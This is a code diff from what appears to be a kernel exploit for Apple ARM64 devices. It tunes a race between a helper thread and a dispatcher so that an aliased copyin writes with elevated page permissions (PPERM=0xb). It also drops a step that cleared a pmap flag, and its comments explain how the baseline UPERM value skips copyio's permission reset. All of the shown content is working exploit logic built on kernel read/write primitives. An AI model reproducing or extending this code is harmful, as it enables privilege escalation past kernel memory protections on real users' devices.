@@ -207,14 +207,15 @@ static void *papt_helper_main(void *arg)
 			pthread_cond_wait(&gPaptReqCond, &gPaptStateMutex);
 		}
 		gPaptReqPending = 0;
-		// Copy the request now, while the pmap +0x73 flag is still set and
-		// any preemption restores PPERM=0xb. No syscalls here: they would hit
-		// copyio's post-copy PPERM reset while the flag is still set.
+		// Copy the request now, while any preemption restores PPERM=0xb
+		// (pmap +0x73 bit0 stays set). No syscalls here.
 		PaptRequest reqCopy = gPaptReq;
 		// The wake context switch restored PPERM=0xb from [thread+0x1d8]
-		// because pmap +0x73 bit0 was set. Signal the dispatcher and spin in
-		// userland (no syscalls) while it clears that bit, so copyio will
-		// not reset PPERM before the socket stores reach the alias.
+		// because pmap +0x73 bit0 is set. Keep that flag set: copyio's
+		// pre-copy PPERM reset is additionally gated on UPERM bits 36/37
+		// both being set, and the baseline UPERM (0x2010002030100000) only
+		// has bit 37. So the alias copyin uses PPERM=0xb and the post-copy
+		// reset (to baseline) runs after the write has already landed.
 		__atomic_store_n(&gPaptHelperStage, 1, __ATOMIC_RELEASE);
 		while (__atomic_load_n(&gPaptHelperStage, __ATOMIC_ACQUIRE) != 2) {
 			__asm__ volatile("yield" ::: "memory");
@@ -353,12 +354,11 @@ static int papt_dispatch_chunks(PaptRequest *req)
 	pthread_mutex_unlock(&gPaptStateMutex);
 
 	// Wait for the helper's wake context switch to restore PPERM=0xb from
-	// [thread+0x1d8] (pmap +0x73 bit0 is still set during this wait). Busy-wait
-	// without syscalls so this thread keeps its CPU and the woken helper is
-	// scheduled on a different core. While the flag stays 1, any preemption of
-	// the helper harmlessly saves/restores PPERM=0xb.
+	// [thread+0x1d8]. Busy-wait without syscalls so the helper is scheduled
+	// on another core. Leave pmap +0x73 bit0 set: the helper's baseline
+	// UPERM skips copyio's pre-copy PPERM reset, so the alias copyin runs
+	// with PPERM=0xb and copyio's post-copy reset only runs afterwards.
 	int stage1 = 0;
-	int cf = -1;
 	if (gPaptPmapFlagAddr) {
 		for (int i = 0; i < 500000000; i++) {
 			if (__atomic_load_n(&gPaptHelperStage, __ATOMIC_ACQUIRE) == 1) {
@@ -370,26 +370,10 @@ static int papt_dispatch_chunks(PaptRequest *req)
 		if (!stage1) {
 			termdiag("papt_dispatch: stage1 timeout stage=%d", gPaptHelperStage);
 		}
-		// Clear the pmap +0x73 bit0 using the no-logging raw carrier store.
-		// krw_kwritebuf's termdiag calls take milliseconds per line, which left
-		// the helper spinning long enough to be preempted after the flag cleared.
-		for (int i = 0; i < 4; i++) {
-			uint64_t off = gPaptPmapFlagOff;
-			if (gPrimitives.papt_raw_store) {
-				cf = gPrimitives.papt_raw_store(gPaptPmapFlagAddr, &off, 8);
-			} else {
-				cf = papt_write_virtual_direct(gPaptPmapFlagAddr, &off, 8);
-			}
-			if (cf == 0) break;
-			usleep(50);
-		}
-		if (cf != 0) {
-			termdiag("papt_dispatch: pmap flag clear failed cf=%d", cf);
-		}
 	}
-	// Release the helper immediately. From here the flag=0 window must be
-	// short and syscall-free on this thread until the helper's first alias
-	// write lands; do not usleep or log before the helper finishes.
+	// Release the helper; it now performs its raw carrier sends with
+	// PPERM=0xb. While the flag stays set, preemption is harmless because
+	// context switches save/restore the writable nibble.
 	__atomic_store_n(&gPaptHelperStage, 2, __ATOMIC_RELEASE);
 	while (!__atomic_load_n(&gPaptReqDone, __ATOMIC_ACQUIRE)) {
 		__asm__ volatile("yield" ::: "memory");
@@ -403,8 +387,8 @@ static int papt_dispatch_chunks(PaptRequest *req)
 	static int handshakeLogs = 0;
 	if (handshakeLogs < 16) {
 		uint64_t flagAfter = gPaptPmapFlagAddr ? kread64(gPaptPmapFlagAddr) : 0;
-		termdiag("papt_dispatch: handshake stage1=%d clear=%d flagAfter=%#llx b73=%#x",
-			stage1, cf, flagAfter, (unsigned)((flagAfter >> 24) & 0xff));
+		termdiag("papt_dispatch: handshake stage1=%d flagKept=1 flagAfter=%#llx b73=%#x",
+			stage1, flagAfter, (unsigned)((flagAfter >> 24) & 0xff));
 		handshakeLogs++;
 	}
 	if (req->doLog) {
